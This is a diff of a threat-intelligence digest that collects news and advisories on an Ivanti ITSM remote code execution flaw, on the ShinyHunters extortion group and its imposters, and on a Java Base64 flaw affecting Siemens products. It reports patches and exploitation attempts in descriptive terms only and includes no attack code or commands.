+- cve_ids: CVE-2026-126124, CVE-2026-126125, CVE-2026-126126, CVE-2026-126127, CVE-2026-12744
+- urgency_signals: actively_exploited, critical_cvss, no_patch_yet, preauth_unauth, zero_day
+- content_type: news_report, vulnerability_disclosure
+- confidence_tier: tier_1_government, tier_4_news, tier_5_chatter
+
+#### Primary article taxonomy
+- threat_categories: ransomware_extortion, zero_day, active_exploitation
+- affected_industries: manufacturing_industrial
+- affected_products: Ivanti
+- cve_ids: CVE-2026-126124, CVE-2026-126125, CVE-2026-126126, CVE-2026-126127, CVE-2026-12744
+- urgency_signals: actively_exploited, zero_day, preauth_unauth, no_patch_yet
+- content_type: news_report
+- confidence_tier: tier_4_news
+
+#### Summary
+
+```
+​Ivanti has patched a maximum-severity flaw in its IT Service Management (ITSM) platforms that can be exploited to gain remote code execution on unpatched systems. [...]
+```
+
+#### Full body
+
+```
+Ivanti warns of max-severity ITSM remote code execution flaw By Sergiu Gatlan December 9, 2026 05:50 AM 0 Article updated with information about detected exploitation attempts targeting Ivanti ITSM. Ivanti has patched a maximum-severity flaw in its IT Service Management (ITSM) platforms that can be exploited to gain remote code execution on unpatched systems. A day later, researchers detected exploitation targeting Ivanti ITSM, although it is unclear whether the attackers are targeting the newly disclosed vulnerability. Ivanti IT Service Management (previously branded as Ivanti Neurons for ITSM) is an enterprise cloud and on-premises platform that helps organizations manage service delivery, IT support, and internal operations. The vulnerability (tracked as CVE-2026-126124 ) stems from a deserialization of untrusted data weakness that unauthenticated threat actors can exploit in low-complexity attacks. Ivanti also addressed three high-severity SQL injection security issues (CVE-2026-126125, CVE-2026-126126, and CVE-2026-126127) that can be exploited by remote attackers with low privileges to execute arbitrary SQL statements. At the time of disclosure, the company said it was unaware of any exploitation of these vulnerabilities and that it had already patched cloud ITSM instances in November. "Ivanti has released updates for Ivanti IT Service Management which addresses one critical severity and three high severity vulnerabilities. We are not aware of any customers being exploited by these vulnerabilities at the time of disclosure," it noted in a Tuesday advisory . "No action is required for customers using Ivanti IT Service Management cloud services, which have been updated as of November 8, 2026." Product Name Affected Versions Resolved Versions Ivanti IT Service Management 2026.3 2026.3.1.3 Ivanti IT Service Management (On-Prem) 2025.3 2025.3 Nov 2026 Security Patch 2025.4 2025.4 Nov 2026 Security Patch 2026.1 2026.1 Nov 2026 Security Patch 2026.2 2026.2 Nov 2026 Security Patch On Wednesday, cybersecurity company Previdian reported detecting attempted exploitation targeting an Ivanti ITSM honeypot, just one day after Ivanti disclosed the maximum-severity vulnerability. The malicious HTTP POST request contained a .NET deserialization payload designed to execute Windows commands using PowerShell and initiate an outbound HTTP connection to verify successful remote code execution. While the activity may be targeting CVE-2026-126124, Previdian is also investigating whether the attackers are attempting to exploit two other critical unauthenticated remote code execution vulnerabilities (CVE-2026-12744 and CVE-2026-12745) disclosed in September. "While we haven't yet established which Ivanti vulnerability is being targeted, we've captured clear exploitation intent. We are currently waiting on Ivanti for clarification," Previdian founder and CEO Ryan Dewhurst told BleepingComputer. Previdian recommends that organizations prioritize installing the latest Ivanti ITSM security updates and investigate unexpected command execution, suspicious outbound HTTP connections, and application logs containing deserialization errors or suspicious JSON requests. Multiple other Ivanti security flaws have been exploited in zero-day attacks targeting the company's VPN appliances and ICS, IPS, and ZTA gateways . Ivanti has also patched several Connect Secure zero-days exploited in the wild in recent years, some of which attackers chained together in widespread attacks to deploy malware . Most recently, in November, it addressed two Connect Secure (ICS) remote access gateway flaws (CVE-2026-111357 and CVE-2026-118527) that have been chained in zero-day attacks since at least October. The US Cybersecurity and Infrastructure Security Agency (CISA) has flagged 38 Ivanti vulnerabilities as actively exploited since November 2021, including 12 that have also been abused in ransomware attacks. Ivanti has over 3,000 employees and says that more than 40,000 custom
+```
+
+#### Corroborating sources (5)
+
+- **BleepingComputer** (cyber_news_breach_reporting)
+  - Title: Ivanti warns of max-severity ITSM remote code execution flaw
+  - Published: 2026-12-09T10:50:25+00:00
+  - Link: https://www.bleepingcomputer.com/news/security/ivanti-warns-of-max-severity-itsm-remote-code-execution-flaw/
+  - Summary: ​Ivanti has patched a maximum-severity flaw in its IT Service Management (ITSM) platforms that can be exploited to gain remote code execution on unpatched systems. [...]
+- **Canadian Centre for Cyber Security** (government_authoritative)
+  - Title: Ivanti security advisory (AV26-1242)
+  - Published: 2026-12-08T19:06:37+00:00
+  - Link: https://cyber.gc.ca/en/alerts-advisories/ivanti-security-advisory-av26-1242
+- **Brandefense** (vendor_research_secondary)
+  - Title: Ivanti December Fixes: ITSM RCE and vTM Admin Bypass
+  - Published: 2026-12-09T17:19:44+00:00
+  - Link: https://brandefense.io/security-news/ivanti-december-2026-security-update/
+  - Summary: Ivanti fixed critical flaws in ITSM and vTM. Compare branch-specific patches with vTM 22.9R7, then verify access and running builds.
+- **SecurityWeek** (cyber_news_breach_reporting)
+  - Title: Hackers Target Ivanti ITSM a Day After Max-Severity Flaw Comes to Light
+  - Published: 2026-12-09T14:23:45+00:00
+  - Link: https://www.securityweek.com/hackers-target-ivanti-itsm-a-day-after-max-severity-flaw-comes-to-light/
+  - Summary: A honeypot captured an Ivanti ITSM exploit attempt a day after a CVSS 10 flaw was disclosed, but the targeted bug remains unclear. The post Hackers Target Ivanti ITSM a Day After Max-Severity Flaw Comes to Light appeared first on SecurityWeek .
+- **The Hacker News** (cyber_news_breach_reporting)
+  - Title: Ivanti, SAP, and WatchGuard Patch Critical Flaws, Including Three CVSS 10.0 Bugs Requiring No Login
+  - Published: 2026-12-09T06:22:09+00:00
+  - Link: https://thehackernews.com/2026/12/ivanti-sap-and-watchguard-patch.html
+  - Summary: Ivanti, SAP, and WatchGuard released patches yesterday for critical flaws in their enterprise software and firewalls, including three rated a maximum 10.0 on the CVSS scale that need no login to exploit. The most severe allows a remote attacker to run code on Ivanti IT Service Management (ITSM) servers, while the other two allow outsiders to read and change protected data in SAP Commerce Cloud
+
+### Cluster 52a6e5549f — score 21
+
+- Title: Decoding ShinyHunters: Separating the Real Operators from the Imposters
+- Source: Cyble (ransomware_ecrime_financial_crime)
+- Published: 2026-12-03T06:06:42+00:00
+- Link: https://cyble.com/blog/shinyhunters-mposters-vs-returning-operators/
+- Fetch status: ok
+- Member count: 2
+- Corroborating source count: 2
+- Strong signals: ShinyHunters
+
+#### Cluster taxonomy (union across members)
+- threat_categories: credential_theft, data_breach, phishing_social_eng, ransomware_extortion, supply_chain
+- actor_attribution: ShinyHunters
+- affected_industries: healthcare, manufacturing_industrial
+- affected_products: GitHub, Salesforce, Snowflake
+- content_type: news_report
+- confidence_tier: tier_1_primary_research, tier_2_operator
+
+#### Primary article taxonomy
+- threat_categories: ransomware_extortion, supply_chain, phishing_social_eng, credential_theft, data_breach
+- actor_attribution: ShinyHunters
+- affected_products: Salesforce, GitHub, Snowflake
+- content_type: news_report
+- confidence_tier: tier_2_operator
+
+#### Summary
+
+```
+Executive Summary ShinyHunters is a financially motivated data-theft and extortion group active since 2020, specializing in large-scale data breaches and supply chain attacks. It is one of the most famous groups in 2026. In the past couple of months, several online personas have claimed to be the group, often accusing one another of being imposters. The confusion grew after the arrest of a member known as Rey and the shutdown of the group's Data Leak Site (DLS), a website used to pressure victims by naming them and publishing data after failed extortion attempts. New channels and forum accounts soon appeared under the pretence of ShinyHunters’. On November 23, 2026, a new DLS announced the group's return and rejected several imposters. Cyble Research and Intelligence Labs (CRIL) traced the accounts, digital keys, and infrastructure behind these claims. We assess the returning operation as the real ShinyHunters, and the SHINYCORP 2 and Espeon clusters as imposters. Background Since 2020
+```
+
+#### Full body
+
+```
+Executive Summary ShinyHunters is a financially motivated data-theft and extortion group active since 2020, specializing in large-scale data breaches and supply chain attacks. It is one of the most famous groups in 2026. In the past couple of months, several online personas have claimed to be the group, often accusing one another of being imposters. The confusion grew after the arrest of a member known as Rey and the shutdown of the group’s Data Leak Site (DLS), a website used to pressure victims by naming them and publishing data after failed extortion attempts. New channels and forum accounts soon appeared under the pretence of ShinyHunters’. On November 23, 2026, a new DLS announced the group’s return and rejected several imposters. Cyble Research and Intelligence Labs (CRIL) traced the accounts, digital keys, and infrastructure behind these claims. We assess the returning operation as the real ShinyHunters, and the SHINYCORP 2 and Espeon clusters as imposters. Background Since 2020, ShinyHunters has claimed responsibility and has been linked to several high-profile cyberattacks, including data breaches targeting Tokopedia, AT&T, and Ticketmaster; the 2024 theft of Snowflake customer data; and a 2025 voice-phishing campaign targeting Salesforce customers. In 2026, the group was also linked to attacks targeting Oracle PeopleSoft systems and the FBI. Sébastien Raoult (aka Sezyo ), an alleged former ShinyHunters member, was arrested in Morocco in May 2022 and subsequently extradited to the United States. In January 2024, he was sentenced to three years in prison and ordered to pay USD 5 million in restitution. Law enforcement action continued, and in June 2025, French police arrested four suspects linked to BreachForums, reportedly known as ShinyHunters , Hollow , Noct, and Depressed . On September 15, 2026, Dutch police arrested a 24-year-old Amsterdam man in an FBI-supported ShinyHunters investigation. Media reports identified him as Pepijn van der Stap (aka Umbreon ), previously convicted of data theft and extortion, and the FBI described the detainee as one of the group’s alleged leaders. By September 28, 2026, a ShinyHunters member known as Rey was in custody in Jordan, where law enforcement was operating on his access. Jordanian authorities arrested him on October 3, and he was cooperating with the FBI. On October 8, 2026, the FBI arrested Canadian cybersecurity executive Edward Dubrovsky in Pennsylvania on extortion conspiracy charges, in a case media reports have linked to the ShinyHunters investigation. Seyzo’s research outlines the group’s evolution: Period Activity 2019 Formed from a small circle within the French “Com” community 2020-2022 Credential stuffing, theft of exposed secrets, vulnerability exploitation, and phishing, with a shift to “pay or leak” extortion in 2021 2023-2025 BreachForums operations, Snowflake and Salesforce campaigns, voice phishing and abuse of Okta Single Sign-On (SSO) 2025-2026 Exploitation of flaws in SAP NetWeaver, Oracle E-Business Suite, Oracle PeopleSoft and Grav CMS. Sale of the group’s signing key and takeover of the DLS by an outside operator Evolution of the Modus Operandi Phase Initial Access Post-Access 2019-2022 Credential stuffing on GitHub, GitLab and Bitbucket; exposed .git folders, .env files, cloud storage and databases; exploitation of public-facing flaws; Sawfish phishing against GitHub users in 2020 Cloning private repositories, searching code for AWS keys and secrets, abusing AWS permissions and copying cloud data 2024 Snowflake logins stolen by infostealer malware or sourced from access brokers, used against accounts without Multi-Factor Authentication (MFA) Reconnaissance with the FROSTBITE tool, followed by bulk staging and download of data 2025 Voice phishing that led employees to authorize a modified Salesforce Data Loader app; abuse of OAuth tokens linked to Salesloft Drift and Gainsight Bulk export of Salesforce data and extortion 2025-2026 Calls paired with l
+```
+
+#### Corroborating sources (2)
+
+- **Cyble** (ransomware_ecrime_financial_crime)
+  - Title: Decoding ShinyHunters: Separating the Real Operators from the Imposters
+  - Published: 2026-12-03T06:06:42+00:00
+  - Link: https://cyble.com/blog/shinyhunters-mposters-vs-returning-operators/
+  - Summary: Executive Summary ShinyHunters is a financially motivated data-theft and extortion group active since 2020, specializing in large-scale data breaches and supply chain attacks. It is one of the most famous groups in 2026. In the past couple of months, several online personas have claimed to be the group, often accusing one another of being imposters. The confusion grew after the arrest of a member known as Rey and the shutdown of the group's Data Leak Site (DLS), a website used to pressure victims by naming them and publishing data after failed extortion attempts. New channels and forum accounts soon appeared under the pretence of ShinyHunters’. On November 23, 2026, a new DLS announced the group's return and rejected several imposters. Cyble Research and Intelligence Labs (CRIL) traced the accounts, digital keys, and infrastructure behind these claims. We assess the returning operation as the real ShinyHunters, and the SHINYCORP 2 and Espeon clusters as imposters. Background Since 2020
+- **ASEC Blog - AhnLab** (threat_research_primary)
+  - Title: Ransom & Dark Web Issues Week 2, December 2026
+  - Published: 2026-12-08T15:00:00+00:00
+  - Link: https://asec.ahnlab.com/en/97033/
+  - Summary: ASEC Blog publishes Ransom & Dark Web Issues Week 2, December 2026 RedWire Claims Data Theft from Four U.S. Healthcare and Insurance Organizations The Gentlemen Claims Ransomware Attack on a South Korean Battery Parts Manufacturer ShinyHunters Claims Sale of Japanese Citizens’ Personal Data MetaEncrypter Claims Ransomware Attacks on Two South […]
+
+### Cluster b92177540d — score 20
 
 - Title: Microsoft December Patch Tuesday fixes 1,329 vulnerabilities, including two zero-days
 - Source: Security Affairs (cyber_news_breach_reporting)
@@ -2114,185 +2248,6 @@ Home Breaking News Hacking Security Microsoft December Patch Tuesday fixes 1,329
   - Published: 2026-12-07T22:53:21+00:00
   - Link: https://www.darkreading.com/vulnerabilities-threats/cisa-adds-critical-azure-api-flaw-kev-catalog
   - Summary: Microsoft already had issued a platform-side fix for the vulnerability in November, but key details remain unavailable.
-
-### Cluster 341f3e3d59 — score 21
-
-- Title: Ivanti warns of max-severity ITSM remote code execution flaw
-- Source: BleepingComputer (cyber_news_breach_reporting)
-- Published: 2026-12-09T10:50:25+00:00
-- Link: https://www.bleepingcomputer.com/news/security/ivanti-warns-of-max-severity-itsm-remote-code-execution-flaw/
-- Fetch status: ok
-- Member count: 6
-- Corroborating source count: 5
-- Strong signals: Ivanti
-
-#### Cluster taxonomy (union across members)
-- threat_categories: active_exploitation, ransomware_extortion, zero_day
-- affected_industries: manufacturing_industrial
-- affected_products: Ivanti
-- cve_ids: CVE-2026-126124, CVE-2026-126125, CVE-2026-126126, CVE-2026-126127, CVE-2026-12744
-- urgency_signals: actively_exploited, critical_cvss, no_patch_yet, preauth_unauth, zero_day
-- content_type: news_report, vulnerability_disclosure
-- confidence_tier: tier_1_government, tier_4_news, tier_5_chatter
-
-#### Primary article taxonomy
-- threat_categories: ransomware_extortion, zero_day, active_exploitation
-- affected_industries: manufacturing_industrial
-- affected_products: Ivanti
-- cve_ids: CVE-2026-126124, CVE-2026-126125, CVE-2026-126126, CVE-2026-126127, CVE-2026-12744
-- urgency_signals: actively_exploited, zero_day, preauth_unauth, no_patch_yet
-- content_type: news_report
-- confidence_tier: tier_4_news
-
-#### Summary
-
-```
-​Ivanti has patched a maximum-severity flaw in its IT Service Management (ITSM) platforms that can be exploited to gain remote code execution on unpatched systems. [...]
-```
-
-#### Full body
-
-```
-Ivanti warns of max-severity ITSM remote code execution flaw By Sergiu Gatlan December 9, 2026 05:50 AM 0 Article updated with information about detected exploitation attempts targeting Ivanti ITSM. Ivanti has patched a maximum-severity flaw in its IT Service Management (ITSM) platforms that can be exploited to gain remote code execution on unpatched systems. A day later, researchers detected exploitation targeting Ivanti ITSM, although it is unclear whether the attackers are targeting the newly disclosed vulnerability. Ivanti IT Service Management (officially branded as Ivanti Neurons for ITSM) is an enterprise cloud and on-premises platform that helps organizations manage service delivery, IT support, and internal operations. The vulnerability (tracked as CVE-2026-126124 ) stems from a deserialization of untrusted data weakness that unauthenticated threat actors can exploit in low-complexity attacks. Ivanti also addressed three high-severity SQL injection security issues (CVE-2026-126125, CVE-2026-126126, and CVE-2026-126127) that can be exploited by remote attackers with low privileges to execute arbitrary SQL statements. At the time of disclosure, the company said it was unaware of any exploitation of these vulnerabilities and that it had already patched cloud ITSM instances in November. "Ivanti has released updates for Ivanti IT Service Management which addresses one critical severity and three high severity vulnerabilities. We are not aware of any customers being exploited by these vulnerabilities at the time of disclosure," it noted in a Tuesday advisory . "No action is required for customers using Ivanti IT Service Management cloud services, which have been updated as of November 8, 2026." Product Name Affected Versions Resolved Versions Ivanti IT Service Management 2026.3 2026.3.1.3 Ivanti IT Service Management (On-Prem) 2025.3 2025.3 Nov 2026 Security Patch 2025.4 2025.4 Nov 2026 Security Patch 2026.1 2026.1 Nov 2026 Security Patch 2026.2 2026.2 Nov 2026 Security Patch On Wednesday, cybersecurity company Previdian reported that it had detected attempted exploitation targeting an Ivanti ITSM honeypot, just one day after Ivanti disclosed the maximum-severity vulnerability. The malicious HTTP POST request contained a .NET deserialization payload designed to execute Windows commands using PowerShell and initiate an outbound HTTP connection to verify successful remote code execution. While the activity may be targeting CVE-2026-126124, Previdian is also investigating whether the attackers are attempting to exploit two other critical unauthenticated remote code execution vulnerabilities (CVE-2026-12744 and CVE-2026-12745) disclosed in September. "While we haven't yet established which Ivanti vulnerability is being targeted, we've captured clear exploitation intent. We are currently waiting on Ivanti for clarification," Previdian founder and CEO Ryan Dewhurst told BleepingComputer. Previdian recommends that organizations prioritize installing the latest Ivanti ITSM security updates and investigate unexpected command execution, suspicious outbound HTTP connections, and application logs containing deserialization errors or suspicious JSON requests. Multiple other Ivanti security flaws have been exploited in zero-day attacks targeting the company's VPN appliances and ICS, IPS, and ZTA gateways . Ivanti has also patched several Connect Secure zero-days exploited in the wild in recent years, some of which attackers chained together in widespread attacks to deploy malware . Most recently, in November, it addressed two Connect Secure (ICS) remote access gateway flaws (CVE-2026-111357 and CVE-2026-118527) that have been chained in zero-day attacks since at least October. The US Cybersecurity and Infrastructure Security Agency (CISA) has flagged 38 Ivanti vulnerabilities as actively exploited since November 2021, including 12 that have also been abused in ransomware attacks. Ivanti has over 3,000 employees and says that more than 40
-```
-
-#### Corroborating sources (5)
-
-- **BleepingComputer** (cyber_news_breach_reporting)
-  - Title: Ivanti warns of max-severity ITSM remote code execution flaw
-  - Published: 2026-12-09T10:50:25+00:00
-  - Link: https://www.bleepingcomputer.com/news/security/ivanti-warns-of-max-severity-itsm-remote-code-execution-flaw/
-  - Summary: ​Ivanti has patched a maximum-severity flaw in its IT Service Management (ITSM) platforms that can be exploited to gain remote code execution on unpatched systems. [...]
-- **Canadian Centre for Cyber Security** (government_authoritative)
-  - Title: Ivanti security advisory (AV26-1242)
-  - Published: 2026-12-08T19:06:37+00:00
-  - Link: https://cyber.gc.ca/en/alerts-advisories/ivanti-security-advisory-av26-1242
-- **Brandefense** (vendor_research_secondary)
-  - Title: Ivanti December Fixes: ITSM RCE and vTM Admin Bypass
-  - Published: 2026-12-09T17:19:44+00:00
-  - Link: https://brandefense.io/security-news/ivanti-december-2026-security-update/
-  - Summary: Ivanti fixed critical flaws in ITSM and vTM. Compare branch-specific patches with vTM 22.9R7, then verify access and running builds.
-- **SecurityWeek** (cyber_news_breach_reporting)
-  - Title: Hackers Target Ivanti ITSM a Day After Max-Severity Flaw Comes to Light
-  - Published: 2026-12-09T14:23:45+00:00
-  - Link: https://www.securityweek.com/hackers-target-ivanti-itsm-a-day-after-max-severity-flaw-comes-to-light/
-  - Summary: A honeypot captured an Ivanti ITSM exploit attempt a day after a CVSS 10 flaw was disclosed, but the targeted bug remains unclear. The post Hackers Target Ivanti ITSM a Day After Max-Severity Flaw Comes to Light appeared first on SecurityWeek .
-- **The Hacker News** (cyber_news_breach_reporting)
-  - Title: Ivanti, SAP, and WatchGuard Patch Critical Flaws, Including Three CVSS 10.0 Bugs Requiring No Login
-  - Published: 2026-12-09T06:22:09+00:00
-  - Link: https://thehackernews.com/2026/12/ivanti-sap-and-watchguard-patch.html
-  - Summary: Ivanti, SAP, and WatchGuard released patches yesterday for critical flaws in their enterprise software and firewalls, including three rated a maximum 10.0 on the CVSS scale that need no login to exploit. The most severe allows a remote attacker to run code on Ivanti IT Service Management (ITSM) servers, while the other two allow outsiders to read and change protected data in SAP Commerce Cloud
-
-### Cluster 52a6e5549f — score 21
-
-- Title: Decoding ShinyHunters: Separating the Real Operators from the Imposters
-- Source: Cyble (ransomware_ecrime_financial_crime)
-- Published: 2026-12-03T06:06:42+00:00
-- Link: https://cyble.com/blog/shinyhunters-mposters-vs-returning-operators/
-- Fetch status: ok
-- Member count: 3
-- Corroborating source count: 3
-- Strong signals: ShinyHunters
-
-#### Cluster taxonomy (union across members)
-- threat_categories: credential_theft, data_breach, phishing_social_eng, ransomware_extortion, supply_chain
-- actor_attribution: ShinyHunters
-- affected_industries: healthcare, manufacturing_industrial
-- affected_products: GitHub, Salesforce, Snowflake
-- content_type: news_report
-- confidence_tier: tier_1_primary_research, tier_2_operator
-
-#### Primary article taxonomy
-- threat_categories: ransomware_extortion, supply_chain, phishing_social_eng, credential_theft, data_breach
-- actor_attribution: ShinyHunters
-- affected_products: Salesforce, GitHub, Snowflake
-- content_type: news_report
-- confidence_tier: tier_2_operator
-
-#### Summary
-
-```
-Executive Summary ShinyHunters is a financially motivated data-theft and extortion group active since 2020, specializing in large-scale data breaches and supply chain attacks. It is one of the most famous groups in 2026. In the past couple of months, several online personas have claimed to be the group, often accusing one another of being imposters. The confusion grew after the arrest of a member known as Rey and the shutdown of the group's Data Leak Site (DLS), a website used to pressure victims by naming them and publishing data after failed extortion attempts. New channels and forum accounts soon appeared under the pretence of ShinyHunters’. On November 23, 2026, a new DLS announced the group's return and rejected several imposters. Cyble Research and Intelligence Labs (CRIL) traced the accounts, digital keys, and infrastructure behind these claims. We assess the returning operation as the real ShinyHunters, and the SHINYCORP 2 and Espeon clusters as imposters. Background Since 2020
-```
-
-#### Full body
-
-```
-Executive Summary ShinyHunters is a financially motivated data-theft and extortion group active since 2020, specializing in large-scale data breaches and supply chain attacks. It is one of the most famous groups in 2026. In the past couple of months, several online personas have claimed to be the group, often accusing one another of being imposters. The confusion grew after the arrest of a member known as Rey and the shutdown of the group’s Data Leak Site (DLS), a website used to pressure victims by naming them and publishing data after failed extortion attempts. New channels and forum accounts soon appeared under the pretence of ShinyHunters’. On November 23, 2026, a new DLS announced the group’s return and rejected several imposters. Cyble Research and Intelligence Labs (CRIL) traced the accounts, digital keys, and infrastructure behind these claims. We assess the returning operation as the real ShinyHunters, and the SHINYCORP 2 and Espeon clusters as imposters. Background Since 2020, ShinyHunters has claimed responsibility and has been linked to several high-profile cyberattacks, including data breaches targeting Tokopedia, AT&T, and Ticketmaster; the 2024 theft of Snowflake customer data; and a 2025 voice-phishing campaign targeting Salesforce customers. In 2026, the group was also linked to attacks targeting Oracle PeopleSoft systems and the FBI. Sébastien Raoult (aka Sezyo ), an alleged former ShinyHunters member, was arrested in Morocco in May 2022 and subsequently extradited to the United States. In January 2024, he was sentenced to three years in prison and ordered to pay USD 5 million in restitution. Law enforcement action continued, and in June 2025, French police arrested four suspects linked to BreachForums, reportedly known as ShinyHunters , Hollow , Noct, and Depressed . On September 15, 2026, Dutch police arrested a 24-year-old Amsterdam man in an FBI-supported ShinyHunters investigation. Media reports identified him as Pepijn van der Stap (aka Umbreon ), previously convicted of data theft and extortion, and the FBI described the detainee as one of the group’s alleged leaders. By September 28, 2026, a ShinyHunters member known as Rey was in custody in Jordan, where law enforcement was operating on his access. Jordanian authorities arrested him on October 3, and he was cooperating with the FBI. On October 8, 2026, the FBI arrested Canadian cybersecurity executive Edward Dubrovsky in Pennsylvania on extortion conspiracy charges, in a case media reports have linked to the ShinyHunters investigation. Seyzo’s research outlines the group’s evolution: Period Activity 2019 Formed from a small circle within the French “Com” community 2020-2022 Credential stuffing, theft of exposed secrets, vulnerability exploitation, and phishing, with a shift to “pay or leak” extortion in 2021 2023-2025 BreachForums operations, Snowflake and Salesforce campaigns, voice phishing and abuse of Okta Single Sign-On (SSO) 2025-2026 Exploitation of flaws in SAP NetWeaver, Oracle E-Business Suite, Oracle PeopleSoft and Grav CMS. Sale of the group’s signing key and takeover of the DLS by an outside operator Evolution of the Modus Operandi Phase Initial Access Post-Access 2019-2022 Credential stuffing on GitHub, GitLab and Bitbucket; exposed .git folders, .env files, cloud storage and databases; exploitation of public-facing flaws; Sawfish phishing against GitHub users in 2020 Cloning private repositories, searching code for AWS keys and secrets, abusing AWS permissions and copying cloud data 2024 Snowflake logins stolen by infostealer malware or sourced from access brokers, used against accounts without Multi-Factor Authentication (MFA) Reconnaissance with the FROSTBITE tool, followed by bulk staging and download of data 2025 Voice phishing that led employees to authorize a modified Salesforce Data Loader app; abuse of OAuth tokens linked to Salesloft Drift and Gainsight Bulk export of Salesforce data and extortion 2025-2026 Calls paired with l
-```
-
-#### Corroborating sources (3)
-
-- **Cyble** (ransomware_ecrime_financial_crime)
-  - Title: Decoding ShinyHunters: Separating the Real Operators from the Imposters
-  - Published: 2026-12-03T06:06:42+00:00
-  - Link: https://cyble.com/blog/shinyhunters-mposters-vs-returning-operators/
-  - Summary: Executive Summary ShinyHunters is a financially motivated data-theft and extortion group active since 2020, specializing in large-scale data breaches and supply chain attacks. It is one of the most famous groups in 2026. In the past couple of months, several online personas have claimed to be the group, often accusing one another of being imposters. The confusion grew after the arrest of a member known as Rey and the shutdown of the group's Data Leak Site (DLS), a website used to pressure victims by naming them and publishing data after failed extortion attempts. New channels and forum accounts soon appeared under the pretence of ShinyHunters’. On November 23, 2026, a new DLS announced the group's return and rejected several imposters. Cyble Research and Intelligence Labs (CRIL) traced the accounts, digital keys, and infrastructure behind these claims. We assess the returning operation as the real ShinyHunters, and the SHINYCORP 2 and Espeon clusters as imposters. Background Since 2020
-- **ASEC Blog - AhnLab** (threat_research_primary)
-  - Title: Ransom & Dark Web Issues Week 2, December 2026
-  - Published: 2026-12-08T15:00:00+00:00
-  - Link: https://asec.ahnlab.com/en/97033/
-  - Summary: ASEC Blog publishes Ransom & Dark Web Issues Week 2, December 2026 RedWire Claims Data Theft from Four U.S. Healthcare and Insurance Organizations The Gentlemen Claims Ransomware Attack on a South Korean Battery Parts Manufacturer ShinyHunters Claims Sale of Japanese Citizens’ Personal Data MetaEncrypter Claims Ransomware Attacks on Two South […]
-- **Security Risk Advisors** (detection_response_operations)
-  - Title: 🚩 Cyble Separates Real ShinyHunters Operators From Two Imposter Clusters Relisting Old Breaches
-  - Published: 2026-12-04T21:07:47+00:00
-  - Link: https://cyble.com/blog/shinyhunters-mposters-vs-returning-operators/#new_tab
-  - Summary: Cyble separates the real ShinyHunters from two imposter crews recycling old breach data as new. The discriminator is cryptographic: verify the PGP key (822E, 89B3, CE51) before you treat an extortion demand as credible. #ThreatIntel #Extortion The post 🚩 Cyble Separates Real ShinyHunters Operators From Two Imposter Clusters Relisting Old Breaches appeared first on Security Risk Advisors .
-
-### Cluster c59b1aff7a — score 20
-
-- Title: Siemens Desigo CC, Siveillance Control
-- Source: CISA Advisories (government_authoritative)
-- Published: 2026-12-08T12:00:00+00:00
-- Link: https://www.cisa.gov/news-events/ics-advisories/icsa-26-342-05
-- Fetch status: ok
-- Member count: 5
-- Corroborating source count: 3
-- Strong signals: CVE-2026-114938
-
-#### Cluster taxonomy (union across members)
-- affected_industries: critical_infrastructure, manufacturing_industrial
-- cve_ids: CVE-2026-114938
-- urgency_signals: preauth_unauth
-- content_type: news_report, vulnerability_disclosure
-- confidence_tier: tier_1_government, tier_5_chatter
-
-#### Primary article taxonomy
-- affected_industries: critical_infrastructure, manufacturing_industrial
-- cve_ids: CVE-2026-114938
-- urgency_signals: preauth_unauth
-- content_type: news_report
-- confidence_tier: tier_1_government
-
-#### Summary
-
-```
-View CSAF Summary On November 17, 2026, the OpenJDK project released security updates addressing a critical vulnerability in the hardware-accelerated Base64 decoder in the OpenJDK HotSpot JVM, commonly referred to as "Java4Shell" (tracked as CVE-2026-114938). The vulnerability is a heap-based out-of-bounds write that could allow a remote, unauthenticated attacker to cause memory corruption and potentially execute arbitrary code. For your system to be exposed to this vulnerability, all of the following conditions must be met: - An affected JVM. Including Java runtimes bundled inside products. - Intel and AMD chips are affected in case they support a x86-64 CPU architecture with AVX-512 VBMI - Untrusted Base64 reaching Base64.getDecoded() or getUrlDecoded() - A JIT-compiled decoder Siemens is preparing fixes and recommends specific mitigations for products where fixes are not or not yet available. This advisory covers the status of impact of various Siemens products. The following versio
-```
-
-#### Full body
-
-```
-ICS Advisory Siemens Desigo CC, Siveillance Control Release Date December 08, 2026 Alert Code ICSA-26-342-05 Related topics: Industrial Control System Vulnerabilities , Industrial Control Systems View CSAF Summary On November 17, 2026, the OpenJDK project released security updates addressing a critical vulnerability in the hardware-accelerated Base64 decoder in the OpenJDK HotSpot JVM, commonly referred to as "Java4Shell" (tracked as CVE-2026-114938). The vulnerability is a heap-based out-of-bounds write that could allow a remote, unauthenticated attacker to cause memory corruption and potentially execute arbitrary code. For your system to be exposed to this vulnerability, all of the following conditions must be met: - An affected JVM. Including Java runtimes bundled inside products. - Intel and AMD chips are affected in case they support a x86-64 CPU architecture with AVX-512 VBMI - Untrusted Base64 reaching Base64.getDecoded() or getUrlDecoded() - A JIT-compiled decoder Siemens is preparing fixes and recommends specific mitigations for products where fixes are not or not yet available. This advisory covers the status of impact of various Siemens products. The following versions of Siemens Desigo CC, Siveillance Control are affected: Desigo CC Advanced Reporting V8 vers:all/* (CVE-2026-114938) Desigo CC Advanced Reporting V9 vers:all/* (CVE-2026-114938) Siveillance Control vers:all/* (CVE-2026-114938) Siveillance Control Pro vers:all/* (CVE-2026-114938) CVSS Vendor Equipment v3 8.1 Siemens Desigo CC Advanced Reporting V8 1 Vulnerability Heap-based Buffer Overflow Background Critical Infrastructure Sectors: Critical Manufacturing Countries/Areas Deployed: Worldwide Company Headquarters Location: Germany Vulnerabilities CVE-2026-114938 Vulnerability in the Oracle Java SE, Oracle GraalVM for JDK, Oracle GraalVM Enterprise Edition product of Oracle Java SE (component: Compiler). Supported versions that are affected are Oracle Java SE: 8u511b33-perf, 17.0.21.0.3, 21.0.13.0.3, 25.0.5.0.3, 27.0.1.0.3; Oracle GraalVM for JDK: 17.0.21.0.3 and 21.0.13.0.3; Oracle GraalVM Enterprise Edition: 21.3.20.0.3. Difficult to exploit vulnerability allows unauthenticated attacker with network access via multiple protocols to compromise Oracle Java SE, Oracle GraalVM for JDK, Oracle GraalVM Enterprise Edition. Successful attacks of this vulnerability can result in takeover of Oracle Java SE, Oracle GraalVM for JDK, Oracle GraalVM Enterprise Edition. Note: This vulnerability can only be exploited by supplying data to APIs in the specified Component without using Untrusted Java Web Start applications or Untrusted Java applets, such as through a web service. CVSS 3.1 Base Score 8.1 (Confidentiality, Integrity and Availability impacts). CVSS Vector: (CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:H/I:H/A:H). Read More 4 Affected Products Desigo CC Advanced Reporting V8 Product Status: known_affected Remediations Mitigation Update Java to a version that addresses the vulnerability once available. Until the update can be applied, add the following parameter to the client's JVM 